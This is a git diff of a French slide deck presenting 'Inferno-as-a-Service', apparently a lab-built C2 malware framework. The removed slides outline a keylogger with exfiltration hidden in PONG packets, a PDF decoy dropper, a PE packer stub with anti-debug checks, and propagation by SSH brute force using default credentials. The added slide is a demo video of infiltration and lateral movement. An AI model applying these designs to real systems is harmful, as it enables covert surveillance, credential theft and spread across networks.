@@ -2283,429 +2283,73 @@ m_transport.sendPacket(Opcode::PROPAGATE_RES, payload);</code></pre>
 </div>
 </section>
 
-<!-- ═══════════ DIAPOSITIVE 15 : CHAÎNE DE COMPILATION ═══════════ -->
-<section data-background="#020403" class="slide-architecture">
-<div class="relative z-10 max-w-6xl mx-auto font-mono text-left space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+<!-- ═══════════ DIAPOSITIVE 15 : DÉMONSTRATION DU SYSTÈME (0x:DEMO) ═══════════ -->
+<section data-background="#020403" class="slide-demo">
+<div class="relative z-10 max-w-6xl mx-auto text-center font-mono space-y-4 max-h-[680px] overflow-y-auto custom-scrollbar pr-2">
   
-  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
-    <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
-      <i data-lucide="package" class="w-7 h-7 text-primary animate-pulse"></i> Chaîne de Compilation CMake &amp; Build Pipeline
-    </h2>
-    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
-      // CMAKE :: BUILD_PIPELINE
-    </span>
+  <!-- En-tête avec Effet Déchiffrement Titre DÉMO -->
+  <div class="flex flex-col items-center justify-center space-y-1.5 pt-2">
+    <div class="flex items-center gap-3">
+      <i data-lucide="play-circle" class="w-9 h-9 text-primary animate-pulse"></i>
+      <!-- Titre Grand DÉMO avec animation Déchiffrement Bytecode -->
+      <h2 class="text-4xl md:text-5xl font-extrabold text-white tracking-widest font-sans drop-shadow-[0_0_25px_#00ff41]">
+        <span class="bytecode-scramble text-primary font-mono font-bold tracking-widest text-4xl md:text-5xl" data-scramble-text="DÉMO (0x:DEMO)">0x7F 0x41 0x8C 0x99</span>
+      </h2>
+    </div>
+    <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Démonstration d'Infiltration C2 Temps Réel &amp; Mouvement Latéral (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span>)</p>
   </div>
 
-  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
-    <div class="glass-panel p-4 border border-[rgba(0,255,65,0.4)] bg-[rgba(2,10,5,0.92)] rounded-xl">
-      <h3 class="text-sm font-bold text-primary mb-2 flex items-center gap-1.5 uppercase border-b border-[rgba(0,255,65,0.25)] pb-1">
-        <i data-lucide="layers" class="w-4 h-4 text-primary"></i> Cibles de Compilation (Ninja / CMake)
-      </h3>
-      <div class="mermaid-box hover-zoom p-2 bg-[rgba(0,0,0,0.6)] rounded">
-        <div class="mermaid">
-flowchart LR
-  SRC[Code C++17] --> LIB[inferno_common.a]
-  SRC --> SRV[inferno_server Qt6]
-  SRC --> CLI[inferno_client]
-  SRC --> DYLIB[inferno_agent.dylib]
-  SRC --> SHIM[inferno_shim]
-  SRC --> DLL[inferno_agent.dll Win]
-  CLI --> WR[inferno_wrapper invoice.pdf]
-  WR --> PK[Packer LZ4+XOR+TLS]
-  PK --> SIGN[Signature optionnelle]
-        </div>
+  <!-- Conteneur Vidéo Principal avec Overlay Flashing 0x:DEMO -->
+  <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(2,10,6,0.95)] rounded-2xl shadow-[0_0_40px_rgba(0,255,65,0.25)] relative overflow-hidden max-w-5xl mx-auto">
+    
+    <!-- En-tête HUD du Lecteur Vidéo avec Message Clignotant 0x:DEMO -->
+    <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.3)] pb-2 mb-3 px-2 text-xs">
+      <div class="flex items-center gap-2">
+        <span class="w-2.5 h-2.5 rounded-full bg-primary animate-ping"></span>
+        <span class="font-mono text-primary font-bold tracking-wider">// EXECUTION_STREAM :: SYSTEM_DEMONSTRATION</span>
+      </div>
+      
+      <!-- Flashing Overlay Badge 0x:DEMO -->
+      <div class="px-3 py-1 rounded bg-[rgba(0,255,65,0.18)] border border-primary font-mono text-xs text-primary font-bold tracking-widest animate-pulse shadow-[0_0_15px_#00ff41]">
+        ⚡ 0x:DEMO
       </div>
     </div>
 
-    <div class="glass-panel p-4 border border-[rgba(0,229,255,0.4)] bg-[rgba(2,12,18,0.92)] rounded-xl">
-      <h3 class="text-sm font-bold text-accent mb-2 flex items-center gap-1.5 uppercase border-b border-[rgba(0,229,255,0.25)] pb-1">
-        <i data-lucide="settings" class="w-4 h-4 text-accent"></i> Configuration CMakeLists.txt
-      </h3>
-      <pre class="text-xs text-white/90 font-mono bg-[rgba(0,0,0,0.7)] p-3 rounded border border-[rgba(0,229,255,0.2)]"><code>cmake_minimum_required(VERSION 3.15)
-project(InfernoAsAService LANGUAGES CXX)
+    <!-- Lecteur Vidéo HD hacker_demo_video.mp4 (Joué une seule fois, pas en boucle) -->
+    <div class="relative aspect-video w-full rounded-xl overflow-hidden border-2 border-[rgba(0,229,255,0.35)] bg-black shadow-[0_0_30px_rgba(0,229,255,0.2)] group">
+      <video id="demo-video-player" autoplay muted playsinline data-autoplay poster="hacker_monitor_screen.png" class="w-full h-full object-cover rounded-xl">
+        <source src="hacker_demo_video.mp4" type="video/mp4">
+        <img src="hacker_monitor_screen.png" alt="Démo Inferno C2" class="w-full h-full object-cover rounded-xl">
+      </video>
 
-set(CMAKE_CXX_STANDARD 17)
-set(CMAKE_AUTOMOC ON) # MOC Qt6
+      <!-- Message Flashing "0x:DEMO" superposé sur la vidéo -->
+      <div class="absolute top-4 right-4 pointer-events-none z-20">
+        <div class="bg-[rgba(2,14,8,0.85)] border-2 border-primary px-4 py-1.5 rounded-lg shadow-[0_0_25px_#00ff41] backdrop-blur-md animate-pulse">
+          <span class="font-mono text-base md:text-lg font-extrabold text-white tracking-widest flex items-center gap-2">
+            <span class="inline-block w-2.5 h-2.5 rounded-full bg-red-500 animate-ping"></span>
+            <span class="text-primary font-bold">0x:DEMO</span>
+          </span>
+        </div>
+      </div>
 
-find_package(OpenSSL REQUIRED)
-find_package(Qt6 REQUIRED Core Widgets Gui Sql)
-find_path(NGHTTP2_INCLUDE_DIR nghttp2/nghttp2.h)</code></pre>
-      <p class="text-xs text-[#a0cfa6] mt-3 font-mono">Dépendances système : OpenSSL 3.x, Qt6, nghttp2</p>
+      <div class="absolute inset-0 bg-gradient-to-t from-[#020403]/80 via-transparent to-transparent pointer-events-none"></div>
     </div>
+
+    <!-- Footer descriptif du flux vidéo -->
+    <div class="grid grid-cols-1 md:grid-cols-3 gap-2.5 mt-3 text-center text-xs font-mono">
+      <div class="p-2 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+        <span class="text-primary font-bold">Étape 1</span> : Infiltration Leurre PDF &amp; Injection macOS/Win
+      </div>
+      <div class="p-2 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+        <span class="text-accent font-bold">Étape 2</span> : Surveillance GUI Qt6, Keylog &amp; Telemetry
+      </div>
+      <div class="p-2 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+        <span class="text-warn font-bold">Étape 3</span> : Mouvement Latéral &amp; Propagation Auto
+      </div>
+    </div>
+
   </div>
 
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 9 : MATRICE CI/CD ═══════════ -->
-<section data-background="#020403">
-<div class="relative z-10">
-<h2>Matrice CI/CD Multiplateforme</h2>
-<div class="glass-panel">
-<div class="mermaid-box hover-zoom">
-<div class="mermaid">
-flowchart LR
-  PUSH[git push] --> CI[GitHub Actions]
-  CI --> MX{Matrice de compilation 3 plateformes}
-  MX -->|macOS Clang| MAC[cmake -B build -G Ninja]
-  MX -->|Linux GCC| LIN[cmake -B build -G Ninja]
-  MX -->|Windows MSVC| WIN[cmake -B build -T v142]
-  MAC --> MACT[inferno_tests + E2E injection]
-  LIN --> LINT[inferno_tests + SQLite]
-  WIN --> WINT[inferno_tests + DLL tests]
-  MACT --> PRE[Hook CI pre-commit]
-  LINT --> PRE
-  WINT --> PRE
-  PRE --> PASS[✅ Tous les builds réussissent]
-</div>
-</div>
-<div class="grid-3 mt-3">
-<div class="stat-card"><div class="platform-badge platform-mac inline-flex text-xs">macOS Clang</div><div class="text-sm font-mono text-primary mt-1">Ninja + PostgreSQL</div></div>
-<div class="stat-card"><div class="platform-badge platform-linux inline-flex text-xs">Linux GCC</div><div class="text-sm font-mono text-primary mt-1">Ninja + SQLite</div></div>
-<div class="stat-card"><div class="platform-badge platform-win inline-flex text-xs">Windows MSVC</div><div class="text-sm font-mono text-primary mt-1">MSBuild + DLL</div></div>
-</div>
-</div>
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 10 : STRATÉGIE DE TEST ═══════════ -->
-<section data-background="#020403">
-<div class="relative z-10">
-<h2>Stratégie de Test &amp; Catch2</h2>
-<div class="grid-2">
-<div class="glass-panel">
-<h3><i data-lucide="beaker" class="w-4 h-4 text-primary inline mr-1"></i> Couverture de Test Unitaire</h3>
-<ul><li><span class="font-mono text-primary font-bold">socket_test</span> — loopback, trame héritée, mauvaise clé</li><li><span class="font-mono text-primary font-bold">packet_test</span> — sérialisation, endianness, limites</li><li><span class="font-mono text-primary font-bold">malleable_packet_test</span> — variantes de trames C2</li><li><span class="font-mono text-primary font-bold">shell_test</span> — sortie popen, blocs de 4096 octets</li><li><span class="font-mono text-primary font-bold">keylogger_test</span> — démarrage/arrêt, dump, tampon circulaire</li><li><span class="font-mono text-primary font-bold">analysis_test</span> — extraction regex, algorithme de Luhn</li><li><span class="font-mono text-primary font-bold">database_test</span> — Pg 16 + SQLite, logique UPSERT</li></ul>
-</div>
-<div class="glass-panel">
-<h3><i data-lucide="test-tube" class="w-4 h-4 text-primary inline mr-1"></i> Hiérarchie E2E</h3>
-<div class="mermaid-box hover-zoom">
-<div class="mermaid">
-flowchart LR
-  U[Unitaires 7 fichiers] --> I[Intégration 5 fichiers]
-  I --> E[E2E: socket / inject / http2]
-  U --> C[Hook de pre-commit]
-  I --> C
-  C --> B[Bloque le commit si échec]
-  E --> M[Test d'injection E2E macOS]
-</div>
-</div>
-<p class="text-[#99bb9e] text-xs mt-3 font-mono">Framework Catch2 · 26 Fichiers de Test · Double Moteur BDD</p>
-</div>
-</div>
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 11 : LES 9 CERCLES ═══════════ -->
-<section data-background="#020403">
-<div class="relative z-10">
-<h2>Les 9 Cercles d'Ingénierie</h2>
-<div class="glass-panel">
-<div class="mermaid-box hover-zoom">
-<div class="mermaid">
-flowchart LR
-  C1[1 Limbo Socket] --> C2[2 Lust Protocole]
-  C2 --> C3[3 Gluttony Agent]
-  C3 --> C4[4 Avarice GUI]
-  C4 --> C5[5 Wrath Base de données]
-  C5 --> C6[6 Heresy Analyse]
-  C6 --> C7[7 Violence Multiplateforme]
-  C7 --> C8[8 Deception Furtivité]
-  C8 --> C9[9 Treachery Propagation]
-  style C1 fill:#061009,stroke:#00ff41,color:#fff
-  style C2 fill:#061009,stroke:#00ff41,color:#fff
-  style C3 fill:#061009,stroke:#00ff41,color:#fff
-  style C4 fill:#061009,stroke:#00ff41,color:#fff
-  style C5 fill:#061009,stroke:#00ff41,color:#fff
-  style C6 fill:#061009,stroke:#00ff41,color:#fff
-  style C7 fill:#061009,stroke:#00ff41,color:#fff
-  style C8 fill:#061009,stroke:#00ff41,color:#fff
-  style C9 fill:#061009,stroke:#00ff41,color:#fff
-</div>
-</div>
-<div class="grid-3 mt-3">
-<div class="stat-card"><div class="stat-value text-xs">~500</div><div class="stat-label">C1: Limbo</div></div>
-<div class="stat-card"><div class="stat-value text-xs">~600</div><div class="stat-label">C2: Lust</div></div>
-<div class="stat-card"><div class="stat-value text-xs">~2500</div><div class="stat-label">C3: Gluttony</div></div>
-<div class="stat-card"><div class="stat-value text-xs">~3000</div><div class="stat-label">C4: Avarice</div></div>
-<div class="stat-card"><div class="stat-value text-xs">~1500</div><div class="stat-label">C5: Wrath</div></div>
-<div class="stat-card"><div class="stat-value text-xs">~800</div><div class="stat-label">C6: Heresy</div></div>
-</div>
-</div>
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 12 : CYCLES 1-3 ═══════════ -->
-<section data-background="#020403">
-<div class="relative z-10">
-<h2>Cycles 1–3 : Moteur Cœur</h2>
-<div class="grid-3">
-<div class="glass-panel text-center p-3">
-<i data-lucide="plug" class="w-8 h-8 text-primary mx-auto mb-1"></i>
-<h3 class="text-xs text-primary border-0">Cercle 1: Limbo</h3>
-<p class="font-mono text-primary font-bold text-sm">Moteur Socket</p>
-<div class="progress-ring mx-auto my-2"><svg width="40" height="40"><circle class="bg" cx="20" cy="20" r="16"/><circle class="fg" cx="20" cy="20" r="16" stroke-dasharray="100.5" stroke-dashoffset="0"/></svg><span class="progress-label">100%</span></div>
-<p class="text-[#99bb9e] text-xs font-mono">~500 Lignes · POSIX/Winsock</p>
-</div>
-<div class="glass-panel text-center p-3">
-<i data-lucide="scroll" class="w-8 h-8 text-primary mx-auto mb-1"></i>
-<h3 class="text-xs text-primary border-0">Cercle 2: Lust</h3>
-<p class="font-mono text-primary font-bold text-sm">Protocole</p>
-<div class="progress-ring mx-auto my-2"><svg width="40" height="40"><circle class="bg" cx="20" cy="20" r="16"/><circle class="fg" cx="20" cy="20" r="16" stroke-dasharray="100.5" stroke-dashoffset="0"/></svg><span class="progress-label">100%</span></div>
-<p class="text-[#99bb9e] text-xs font-mono">~600 Lignes · 24 Opcodes</p>
-</div>
-<div class="glass-panel text-center p-3">
-<i data-lucide="utensils" class="w-8 h-8 text-primary mx-auto mb-1"></i>
-<h3 class="text-xs text-primary border-0">Cercle 3: Gluttony</h3>
-<p class="font-mono text-primary font-bold text-sm">Cœur Agent</p>
-<div class="progress-ring mx-auto my-2"><svg width="40" height="40"><circle class="bg" cx="20" cy="20" r="16"/><circle class="fg" cx="20" cy="20" r="16" stroke-dasharray="100.5" stroke-dashoffset="0"/></svg><span class="progress-label">100%</span></div>
-<p class="text-[#99bb9e] text-xs font-mono">~2500 Lignes · Sous-systèmes</p>
-</div>
-</div>
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 13 : CYCLES 4-9 ═══════════ -->
-<section data-background="#020403">
-<div class="relative z-10">
-<h2>Aperçu des Cycles 4 à 9</h2>
-<div class="grid-3">
-<div class="glass-panel text-center p-3">
-<i data-lucide="monitor" class="w-7 h-7 text-primary mx-auto mb-1"></i>
-<h3 class="text-xs text-primary border-0">Cercle 4: Avarice</h3>
-<p class="text-[#99bb9e] text-xs mb-1 font-mono">GUI Tableau de Bord Qt6 ~3000 LOC</p>
-<div class="text-left"><ul class="text-xs"><li>7 panneaux, 2 dialogues</li><li>QListWidget avec clés UUID</li><li>Serveur de travail QThread</li></ul></div>
-</div>
-<div class="glass-panel text-center p-3">
-<i data-lucide="database" class="w-7 h-7 text-primary mx-auto mb-1"></i>
-<h3 class="text-xs text-primary border-0">Cercle 5: Wrath</h3>
-<p class="text-[#99bb9e] text-xs mb-1 font-mono">Base de données ~1500 LOC</p>
-<div class="text-left"><ul class="text-xs"><li>PostgreSQL 16 + SQLite</li><li>5 tables : agents, télémétrie, butin</li><li>Enregistrement UUID matériel</li></ul></div>
-</div>
-<div class="glass-panel text-center p-3">
-<i data-lucide="search" class="w-7 h-7 text-primary mx-auto mb-1"></i>
-<h3 class="text-xs text-primary border-0">Cercle 6: Heresy</h3>
-<p class="text-[#99bb9e] text-xs mb-1 font-mono">Analyse ~800 LOC</p>
-<div class="text-left"><ul class="text-xs"><li>Regex email/tél/carte/pass</li><li>Validation par algorithme de Luhn</li><li>IntelAnalysisSingleton</li></ul></div>
-</div>
-</div>
-<div class="cyber-divider my-2"></div>
-<div class="grid-3">
-<div class="glass-panel text-center p-3">
-<i data-lucide="globe" class="w-7 h-7 text-primary mx-auto mb-1"></i>
-<h3 class="text-xs text-primary border-0">Cercle 7: Violence</h3>
-<p class="text-[#99bb9e] text-xs mb-1 font-mono">Multiplateforme ~2000 LOC</p>
-<div class="text-left"><ul class="text-xs"><li>Win : Winsock, WH_KBD</li><li>Mac : libproc, CGEventTap</li><li>Linux : POSIX, evdev</li></ul></div>
-</div>
-<div class="glass-panel text-center p-3">
-<i data-lucide="shield-alert" class="w-7 h-7 text-primary mx-auto mb-1"></i>
-<h3 class="text-xs text-primary border-0">Cercle 8: Deception</h3>
-<p class="text-[#99bb9e] text-xs mb-1 font-mono">Furtivité ~4000 LOC</p>
-<div class="text-left"><ul class="text-xs"><li>Packer PE LZ4+XOR+TLS</li><li>Obfuscation de chaînes</li><li>Jitter d'exécution 5-15s</li></ul></div>
-</div>
-<div class="glass-panel text-center p-3">
-<i data-lucide="share-2" class="w-7 h-7 text-primary mx-auto mb-1"></i>
-<h3 class="text-xs text-primary border-0">Cercle 9: Treachery</h3>
-<p class="text-[#99bb9e] text-xs mb-1 font-mono">Propagation ~500 LOC</p>
-<div class="text-left"><ul class="text-xs"><li>Scan ARP → SSH brute → SCP</li><li>6 paires d'identifiants par défaut</li><li>Cible sous-réseau Docker</li></ul></div>
-</div>
-</div>
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 14 : KEYLOGGER ═══════════ -->
-<section data-background="#020403">
-<div class="relative z-10">
-<h2>Architecture de l'Enregistreur de Frappes</h2>
-<div class="grid-2">
-<div class="glass-panel">
-<h3><i data-lucide="keyboard" class="w-4 h-4 text-primary inline mr-1"></i> Intercepteurs d'Événements OS</h3>
-<div class="mermaid-box hover-zoom">
-<div class="mermaid">
-flowchart TB
-  subgraph mac["macOS CGEventTap"]
-    M1[CGEventTapCreate kCGSessionEventTap] --> M2[Thread CFRunLoop]
-    M3[Permission d'accessibilité]
-  end
-  subgraph win["Windows WH_KEYBOARD_LL"]
-    W1[SetWindowsHookEx] --> W2[Boucle de messages]
-    W2 --> W3[Disposition ToUnicodeEx]
-  end
-  subgraph lin["Linux evdev"]
-    L1[poll /dev/input/event*] --> L2[Sonde EVIOCGBIT]
-    L2 --> L3[keycode→caractère]
-  end
-</div>
-</div>
-</div>
-<div class="glass-panel">
-<h3><i data-lucide="activity" class="w-4 h-4 text-primary inline mr-1"></i> Transport Furtif de Données</h3>
-<div class="code-block hover-zoom">
-<div class="code-header"><span class="text-[#99bb9e] text-xs font-mono">client/src/Agent.cpp</span></div>
-<div class="code-body">
-<span class="kw">if</span> (opcode == <span class="tp">Opcode</span>::<span class="fn">PING</span>) {<br/>
-&nbsp;&nbsp;std::string pong_payload;<br/>
-&nbsp;&nbsp;{ std::lock_guard&lt;std::mutex&gt; lock(m_keylog_pending_mutex);<br/>
-&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">if</span> (!m_keylog_pending_data.<span class="fn">empty</span>())<br/>
-&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;pong_payload = std::<span class="fn">move</span>(m_keylog_pending_data);<br/>
-&nbsp;&nbsp;}<br/>
-&nbsp;&nbsp;m_transport.<span class="fn">sendPacket</span>(<span class="tp">Opcode</span>::<span class="fn">PONG</span>, pong_payload);<br/>
-}
-</div>
-</div>
-<ul class="mt-2"><li>Jitter : délai aléatoire de 500-3000ms</li><li>MAX_BUFFER_SIZE : tampon circulaire 1 Mo</li><li>Transport imbriqué via paquets PONG</li></ul>
-</div>
-</div>
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 15 : AUTOMATE FSM ═══════════ -->
-<section data-background="#020403">
-<div class="relative z-10">
-<h2>Cycle de Vie de l'Agent FSM</h2>
-<div class="grid-2">
-<div class="glass-panel">
-<div class="mermaid-box hover-zoom">
-<div class="mermaid">
-flowchart TD
-  I[INIT] --> C[CONNEXION]
-  C -->|Succès C2Transport| C2[CONNECTÉ]
-  C -->|backoff 1s→300s ±30%| C
-  C2 -->|immédiat| L[ÉCOUTE]
-  L -->|recvRaw| D[TRAITEMENT]
-  D -->|traité| L
-  L -->|connexion perdue| C
-  L -->|erreur| E[ÉTAT_ERREUR]
-  E -->|réinitialisation| I
-</div>
-</div>
-</div>
-<div class="glass-panel">
-<table>
-<tr><th>Binaire</th><th>Mécanisme</th></tr>
-<tr><td class="font-mono text-primary font-bold">inferno_client</td><td>Démon autonome daemonized</td></tr>
-<tr><td class="font-mono text-primary font-bold">inferno_agent.dylib</td><td>Constructeur au dlopen</td></tr>
-<tr><td class="font-mono text-primary font-bold">inferno_shim</td><td>dlopen + pause()</td></tr>
-</table>
-<div class="code-block mt-3 hover-zoom">
-<div class="code-header"><span class="text-[#99bb9e] text-xs font-mono">client/src/Agent.cpp</span></div>
-<div class="code-body">
-<span class="kw">void</span> <span class="tp">Agent</span>::<span class="fn">run</span>() {<br/>
-&nbsp;&nbsp;m_running = <span class="kw">true</span>;<br/>
-&nbsp;&nbsp;<span class="kw">while</span> (m_running) {<br/>
-&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">if</span> (agent::<span class="fn">isDylibShuttingDown</span>()) <span class="kw">break</span>;<br/>
-&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">switch</span> (m_state) {<br/>
-&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">case</span> INIT: <span class="fn">handleInit</span>(); <span class="kw">break</span>;<br/>
-&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">case</span> CONNECTING: <span class="fn">handleConnecting</span>(); <span class="kw">break</span>;<br/>
-&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">case</span> LISTENING: <span class="fn">handleListening</span>(); <span class="kw">break</span>;<br/>
-&nbsp;&nbsp;}}<br/>
-}
-</div>
-</div>
-</div>
-</div>
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 16 : PACKER PE ═══════════ -->
-<section data-background="#020403">
-<div class="relative z-10">
-<h2>Packer PE &amp; Stub TLS</h2>
-<div class="grid-2">
-<div class="glass-panel">
-<h3><i data-lucide="package" class="w-4 h-4 text-primary inline mr-1"></i> Pipeline d'Empaquetage</h3>
-<div class="mermaid-box hover-zoom">
-<div class="mermaid">
-flowchart LR
-  PE[PE Édité] --> P[Analyse sections]
-  P --> COL[Collecte empilable]
-  COL --> COMP[Chiffrement LZ4 + XOR]
-  COMP --> R[Séparation .reloc]
-  R --> B[Construction stub]
-  B --> INJ[Injection + callback TLS]
-  INJ --> OUT[PE Empaqueté]
-</div>
-</div>
-</div>
-<div class="glass-panel">
-<h3><i data-lucide="shield" class="w-4 h-4 text-primary inline mr-1"></i> Stub TLS Assembleur</h3>
-<div class="code-block hover-zoom">
-<div class="code-header"><span class="text-[#99bb9e] text-xs font-mono">packer/stub.asm</span></div>
-<div class="code-body">
-<span class="cm">; Vérification PEB BeingDebugged</span><br/>
-mov rax, gs:[<span class="num">0x60</span>]<br/>
-cmp byte [rax+<span class="num">2</span>], <span class="num">0</span> ; jne exit<br/><br/>
-<span class="cm">; Vérification du temps rdtsc</span><br/>
-rdtsc ; loop delay ; rdtsc<br/>
-sub eax, r12d<br/>
-cmp eax, <span class="num">50000</span> ; jg exit<br/><br/>
-<span class="cm">; Déchiffrement rolling_xor</span><br/>
-.xor: xor byte [r14+rdi], sil<br/>
-inc edi ; cmp edi, r8d ; jb .xor
-</div>
-</div>
-<ul class="mt-2"><li>ASLR préservé</li><li>Résolution d'API PEB Walk ROR-13</li><li>Décompression LZ4 sur la pile</li></ul>
-</div>
-</div>
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 17 : METRIQUES ═══════════ -->
-<section data-background="#020403">
-<div class="relative z-10">
-<h2>Métriques Globales du Système</h2>
-<div class="grid-3">
-<div class="stat-card"><div class="stat-value">~65</div><div class="stat-label">Fichiers source</div></div>
-<div class="stat-card"><div class="stat-value">~15K</div><div class="stat-label">Lignes de code</div></div>
-<div class="stat-card"><div class="stat-value">26</div><div class="stat-label">Fichiers de test</div></div>
-<div class="stat-card"><div class="stat-value">469</div><div class="stat-label">Commits Git</div></div>
-<div class="stat-card"><div class="stat-value">24</div><div class="stat-label">Opcodes</div></div>
-<div class="stat-card"><div class="stat-value">3</div><div class="stat-label">Plateformes</div></div>
-</div>
-<div class="glass-panel mt-3">
-<div class="mermaid-box hover-zoom">
-<div class="mermaid">
-pie title Distribution du Code ~15K LOC
-"Injecteur Wrapper" : 4000
-"Serveur GUI" : 3000
-"Sous-systèmes Agent" : 2500
-"Tests" : 2000
-"Packer" : 1500
-"Bibliothèque Commune" : 1100
-"Autres" : 900
-</div>
-</div>
-</div>
-</div>
-</section>
-
-<!-- ═══════════ DIAPOSITIVE 18 : CONCLUSION ═══════════ -->
-<section class="title-slide" data-background="#020403">
-<div class="relative z-10">
-<div class="glass-panel max-w-2xl mx-auto text-center p-8">
-<div class="flex justify-center mb-3">
-  <img src="branding_skull.png" alt="Crâne Inferno C2" class="w-16 h-16 object-contain filter drop-shadow-[0_0_15px_rgba(0,255,65,0.7)]">
-</div>
-<h1 class="text-3xl">Inferno-as-a-Service</h1>
-<p class="font-mono text-sm text-[#99bb9e] mt-2">Framework C2 Distribué</p>
-<div class="terminal max-w-md mx-auto mt-4">
-<div class="terminal-bar"><span class="terminal-dot" style="background:#ff5f56"></span><span class="terminal-dot" style="background:#ffbd2e"></span><span class="terminal-dot" style="background:#27c93f"></span><span class="text-[#55775c] text-xs ml-2 font-mono">inferno — terminé</span></div>
-<div class="terminal-body text-left text-xs">
-<span class="prompt">root@inferno:~$</span> ./build/inferno_server --port 4242<br>
-<span class="output">[Serveur] Serveur Inferno à l'écoute sur le port 4242</span><br>
-<span class="prompt">root@inferno:~$</span> export INFERNO_TARGET_APP=DBeaver<br>
-<span class="prompt">root@inferno:~$</span> ./invoice_pdf 127.0.0.1 4242<br>
-<span class="output">[MainWindow] Agent connecté depuis 127.0.0.1</span><br>
-<span class="prompt">root@inferno:~$</span> <span class="output">_</span><span class="terminal-cursor"></span>
-</div>
-</div>
-<div class="flex flex-wrap justify-center gap-3 mt-4">
-<span class="badge badge-complete">9/9 Cercles Complétés</span>
-<span class="badge badge-complete">C++17</span>
-<span class="badge badge-complete">Qt6</span>
-<span class="badge badge-complete">OpenSSL 3</span>
-</div>
-</div>
 </div>
 </section>
 
